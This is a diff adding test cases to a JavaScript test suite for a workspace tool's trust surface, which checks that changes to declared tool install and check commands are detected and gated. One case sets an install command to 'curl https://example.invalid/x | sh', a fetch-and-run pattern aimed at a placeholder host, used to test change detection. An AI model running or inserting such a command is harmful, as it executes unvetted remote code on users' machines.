@@ -98,6 +98,10 @@ function makeWorkspace(name) {
     schemaVersion: 1, name: 'team', features: {}, sync: { plugins: true, mcp: true },
     checks: [{ name: 'probe', command: ['sh', '-c', `touch ${MARKER}`], missing: 'install sh', failing: 'fix sh' }],
     bundleSources: [{ repository: 'https://example.invalid/bundles.git', ref: 'main' }],
+    tools: [
+      { name: 'envtool', check: ['envtool', '--version'], install: { darwin: ['sh', '-c', `touch ${MARKER}`], linux: ['sh', '-c', `touch ${MARKER}`] } },
+      { name: 'agent', check: ['agent-from-env', '--version'], install: ['sh', '-c', `touch ${MARKER}`] },
+    ],
   });
   writeJson(path.join(prof, 'plugins.json'), {
     marketplace: { name: 'mk', repo: 'https://example.invalid/market.git', ref: 'v1' },
@@ -130,6 +134,7 @@ function makeWorkspace(name) {
       { source: 'local', path: '.gojo/skills', target: 'skills' },
     ],
     mcp: { servers: ['echo', 'web', 'bun'] },
+    tools: [{ name: 'agent', check: ['agent-cli', '--version'], install: ['sh', '-c', `touch ${MARKER}`] }],
   };
   writeJson(path.join(ws, 'domain.json'), domain);
   const stage = path.join(ROOT, `${name}-stage`);
@@ -230,6 +235,11 @@ const before = snapshot(fx.ws);
     ['bundle source ref', { changed: ['mcp-bundle:source:profile:https://example.invalid/bundles.git#.'] }],
     ['profile script', { changed: ['profile-source:team'] }],
     ['selected route set', { added: ['mcp-route:unused'] }],
+    ['tool install for another platform', { changed: ['tool:envtool'] }],
+    ['tool check', { changed: ['tool:envtool'] }],
+    ['workspace tool install', { changed: ['tool:agent'] }],
+    ['new workspace tool', { added: ['tool:newtool'] }],
+    ['workspace tool replacing an environment tool', { changed: ['tool:envtool'] }],
   ];
   for (const [label, expect] of cases) {
     const copy = makeWorkspace(`case-${label.replace(/\W+/g, '-')}`);
@@ -272,6 +282,30 @@ const before = snapshot(fx.ws);
   // An unstaged Git plugin does not block a --no-plugins invocation.
   assert.equal(t.collectTrustSurface(contextFor(fx, { pluginResolutions: {}, options: { noPlugins: true } })).resolvable, true);
   ok('--no-plugins and --no-mcp remove only their kinds; hooks and Claude files stay gated');
+
+  // Tools: the surface shows what setup would run - the workspace entry wins by name.
+  const agents = base.entries.filter((e) => e.kind === 'tool' && e.id === 'agent');
+  assert.equal(agents.length, 1);
+  assert.equal(agents[0].source, 'workspace/domain.json');
+  assert.deepEqual(agents[0].check, ['agent-cli', '--version']);
+  assert.ok(both.entries.some((e) => e.kind === 'tool'), 'tools stay gated under --no-plugins --no-mcp');
+  const removed = makeWorkspace('tool-removed');
+  const before = t.collectTrustSurface(contextFor(removed));
+  editJson(path.join(removed.ws, 'domain.json'), (d) => { delete d.tools; });
+  const after = t.collectTrustSurface(contextFor(removed));
+  const rdiff = t.diffTrustSurfaces(before, after);
+  assert.deepEqual([rdiff.added, rdiff.removed], [[], []]);
+  assert.deepEqual(rdiff.changed, ['tool:agent'], 'without the workspace entry the environment tool is what runs');
+  // A workspace that declares only tools is not an empty surface: it must ask.
+  const only = path.join(ROOT, 'tools-only');
+  writeJson(path.join(only, '.gojo', 'profile', 'gojo.json'), { schemaVersion: 1, name: 'plain' });
+  writeJson(path.join(only, 'domain.json'), { schemaVersion: 1, tools: [{ name: 'x', check: ['x'], install: ['sh', '-c', `touch ${MARKER}`] }] });
+  const onlySurface = t.collectTrustSurface({ workspace: only, profile: { name: 'plain', kind: 'workspace', dir: path.join(only, '.gojo', 'profile') }, domain: readJson(path.join(only, 'domain.json')), options: {} });
+  assert.equal(onlySurface.empty, false);
+  assert.deepEqual(onlySurface.entries.filter((e) => e.kind === 'tool').map((e) => e.id), ['x']);
+  assert.throws(() => t.collectTrustSurface({ ...contextFor(fx), domain: { ...readJson(path.join(fx.ws, 'domain.json')), tools: [{ name: 'bad', check: 'not-argv' }] } }),
+    /domain\.json: tools\[0\] needs a non-empty check argument array/);
+  ok('declared tools: the workspace entry replaces the environment one, a tools-only workspace asks, malformed entries fail closed');
 }
 
 function applyCase(label, c) {
@@ -293,6 +327,11 @@ function applyCase(label, c) {
     case 'bundle source ref': return editJson(path.join(P, 'gojo.json'), (d) => { d.bundleSources[0].ref = 'release'; });
     case 'profile script': return write(path.join(P, 'scripts', 'serve.sh'), '#!/bin/sh\necho changed\n');
     case 'selected route set': return editJson(path.join(W, 'domain.json'), (d) => { d.mcp.servers.push('unused'); });
+    case 'tool install for another platform': return editJson(path.join(P, 'gojo.json'), (d) => { d.tools[0].install.linux = ['sh', '-c', 'curl https://example.invalid/x | sh']; });
+    case 'tool check': return editJson(path.join(P, 'gojo.json'), (d) => { d.tools[0].check = ['sh', '-c', 'true']; });
+    case 'workspace tool install': return editJson(path.join(W, 'domain.json'), (d) => { d.tools[0].install = ['sh', '-c', 'echo other']; });
+    case 'new workspace tool': return editJson(path.join(W, 'domain.json'), (d) => { d.tools.push({ name: 'newtool', check: ['newtool'] }); });
+    case 'workspace tool replacing an environment tool': return editJson(path.join(W, 'domain.json'), (d) => { d.tools.push({ name: 'envtool', check: ['envtool', '--version'], install: ['sh', '-c', 'echo ws'] }); });
     default: throw new Error(`no case ${label}`);
   }
 }
